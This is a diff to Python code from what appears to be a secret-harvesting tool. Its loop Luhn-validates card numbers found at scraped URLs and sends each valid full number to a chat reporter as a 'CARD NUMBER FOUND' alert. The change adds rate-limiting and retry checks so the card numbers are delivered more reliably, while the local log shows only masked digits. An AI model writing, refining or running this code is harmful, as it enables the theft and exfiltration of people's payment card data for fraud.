@@ -136,15 +136,19 @@ async def validate_loop(concurrency: int, dry_run: bool):
             if _luhn_ok(digits):
                 if reporter and not dry_run:
                     try:
-                        await reporter.send_message(
-                            f"💳 <b>CARD NUMBER FOUND</b>\n"
-                            f"Type: <b>{row['secret_type']}</b>\n"
-                            f"Number: <code>{digits}</code>\n"
-                            f"Source: <code>{(row['url'] or '')[:120]}</code>"
-                        )
-                        total_cards += 1
-                        logger.info(f"  CARD: {row['secret_type']} {digits[:6]}****")
-                        return
+                        async with sem:   # same semaphore — no burst flood
+                            msg = await reporter.send_message(
+                                f"💳 <b>CARD NUMBER FOUND</b>\n"
+                                f"Type: <b>{row['secret_type']}</b>\n"
+                                f"Number: <code>{digits}</code>\n"
+                                f"Source: <code>{(row['url'] or '')[:120]}</code>"
+                            )
+                        if msg is not None:   # None = reporter failed after retries
+                            total_cards += 1
+                            logger.info(f"  CARD: {row['secret_type']} {digits[:6]}****")
+                            return
+                        else:
+                            logger.debug(f"  Card send returned None (rate limit?) — skipping")
                     except Exception as e:
                         logger.debug(f"  Card post error: {e}")
             total_skip += 1
